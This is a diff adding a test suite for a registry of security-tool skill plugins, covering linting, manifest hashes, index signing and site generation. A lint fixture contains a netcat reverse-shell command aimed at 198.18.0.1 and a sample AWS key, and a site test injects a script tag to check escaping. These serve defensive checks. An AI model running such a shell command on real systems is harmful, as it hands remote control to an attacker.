@@ -1,0 +1,83 @@
+import { test, expect } from "bun:test";
+import { mkdtempSync, cpSync, writeFileSync, mkdirSync, readFileSync, chmodSync, existsSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+import { generateKeyPairSync } from "node:crypto";
+import { ROOT, loadPlugins, loadConfig, sha256 } from "../tools/lib.ts";
+import { lintPlugin, AUTHORISED_USE } from "../tools/lint.ts";
+import { outputs, registryIndex } from "../tools/build.ts";
+import { signIndex, verifyIndex } from "../tools/sign.ts";
+import { buildSite } from "../tools/site.ts";
+
+const copyRepo = () => {
+  const d = mkdtempSync(join(tmpdir(), "sandy-skills-"));
+  for (const f of ["sandy.registry.yaml", "plugins"]) cpSync(join(ROOT, f), join(d, f), { recursive: true });
+  return d;
+};
+const skill = (name: string, fm: string, body: string) => `---\nname: ${name}\n${fm}\n---\n${body}`;
+const GOOD_BODY = `\n# X\n\n## Authorised use\n\n${AUTHORISED_USE}\n\nBody.\n`;
+
+test("the real repo passes lint and its generated manifests are committed and current", () => {
+  for (const p of loadPlugins()) expect(lintPlugin(p)).toEqual([]);
+  for (const [rel, body] of Object.entries(outputs())) expect(readFileSync(join(ROOT, rel), "utf8")).toBe(body);
+});
+
+test("lint catches spec and policy violations", () => {
+  const d = copyRepo();
+  const sd = join(d, "plugins/nmap/skills");
+  mkdirSync(join(sd, "Bad_Name"), { recursive: true });
+  writeFileSync(join(sd, "Bad_Name/SKILL.md"), skill("Bad_Name", "description: Helps.\nmetadata:\n  sandy.plugin: nmap\n  sandy.risk: intrusive\n  sandy.tools: hydra", "no preamble\nnc -e /bin/sh 198.18.0.1\nsee [x](../../secret.md)\n"));
+  mkdirSync(join(sd, "nmap-xml-triage/scripts"));
+  writeFileSync(join(sd, "nmap-xml-triage/scripts/run.sh"), "echo hi\n");
+  chmodSync(join(sd, "nmap-xml-triage/scripts/run.sh"), 0o755);
+  writeFileSync(join(sd, "nmap-xml-triage/notes.md"), "AKIAABCDEFGHIJKLMNOP and target.acme-corp.com\n");
+  const msgs = lintPlugin(loadPlugins(d).find((p) => p.spec.name === "nmap")!, d).map((p) => p.message).join("\n");
+  for (const want of ["lowercase letters", "say when to use", "sandy.tools lists \"hydra\"", "Authorised use", "netcat shell", "public IP 198.18.0.1",
+    "link ../../secret.md", "scripts/ is not allowed", "file type .sh", "AWS access key", "domain target.acme-corp.com", "lower than its riskiest skill"]) expect(msgs).toContain(want);
+});
+
+test("a valid new skill passes", () => {
+  const d = copyRepo();
+  mkdirSync(join(d, "plugins/core/skills/new-skill"));
+  writeFileSync(join(d, "plugins/core/skills/new-skill/SKILL.md"), skill("new-skill", "description: Does a thing. Use when the operator asks for it.\nmetadata:\n  sandy.plugin: core\n  sandy.risk: passive\n  sandy.tools: \"\"", GOOD_BODY));
+  expect(lintPlugin(loadPlugins(d).find((p) => p.spec.name === "core")!, d)).toEqual([]);
+});
+
+test("index lists every skill file with a matching hash, and the signature round-trips", () => {
+  const idx = registryIndex(loadConfig(), loadPlugins(), "2026-12-07T00:00:00Z");
+  const nmap = idx.plugins.find((p) => p.name === "nmap")!;
+  expect(nmap.ref).toBe(`nmap@${nmap.version}`);
+  expect(nmap.files.map((f) => f.path)).toContain("skills/nmap-nse-selection/references/nse-categories.md");
+  for (const f of nmap.files) expect(sha256(readFileSync(join(ROOT, "plugins/nmap", f.path)))).toBe(f.sha256);
+  const k = generateKeyPairSync("ed25519");
+  const pem = k.privateKey.export({ type: "pkcs8", format: "pem" }) as string;
+  const pub = k.publicKey.export({ type: "spki", format: "der" }).toString("base64");
+  const bytes = Buffer.from(JSON.stringify(idx));
+  const sig = JSON.stringify(signIndex(bytes, pem));
+  expect(verifyIndex(bytes, sig, [pub])).toBe(true);
+  expect(verifyIndex(Buffer.from(JSON.stringify({ ...idx, renames: { x: null } })), sig, [pub])).toBe(false);
+  const other = generateKeyPairSync("ed25519").publicKey.export({ type: "spki", format: "der" }).toString("base64");
+  expect(verifyIndex(bytes, sig, [other])).toBe(false);
+});
+
+test("website: a page per plugin and skill, install commands, escaped HTML, configurable domain", () => {
+  const d = copyRepo();
+  writeFileSync(join(d, "sandy.registry.yaml"), readFileSync(join(d, "sandy.registry.yaml"), "utf8").replace(/siteUrl: .*/, "siteUrl: https://skills.example.com"));
+  const sk = join(d, "plugins/core/skills/scope-check/SKILL.md");
+  writeFileSync(sk, readFileSync(sk, "utf8") + "\n<script>alert(1)</script>\n");
+  const out = join(d, "site");
+  buildSite(out, d);
+  const home = readFileSync(join(out, "index.html"), "utf8");
+  expect(home).toContain('href="/plugins/nmap/"');
+  expect(home).toContain('<link rel="canonical" href="https://skills.example.com/">');
+  const page = readFileSync(join(out, "skills/scope-check/index.html"), "utf8");
+  expect(page).not.toContain("<script>alert(1)</script>");
+  expect(page).toContain("&lt;script&gt;alert(1)&lt;/script&gt;");
+  const nmap = readFileSync(join(out, "skills/nmap-xml-triage/index.html"), "utf8");
+  expect(nmap).toContain("npx skills add OWNER/sandy-skills --skill nmap-xml-triage");
+  expect(nmap).toContain("/plugin install nmap@sandy");
+  expect(nmap).toContain("codex plugin add nmap@sandy");
+  expect(readFileSync(join(out, "CNAME"), "utf8").trim()).toBe("skills.example.com");
+  expect(readFileSync(join(out, "sitemap.xml"), "utf8")).toContain("https://skills.example.com/skills/whatweb-fingerprinting/");
+  expect(existsSync(join(out, "llms.txt"))).toBe(true);
+});
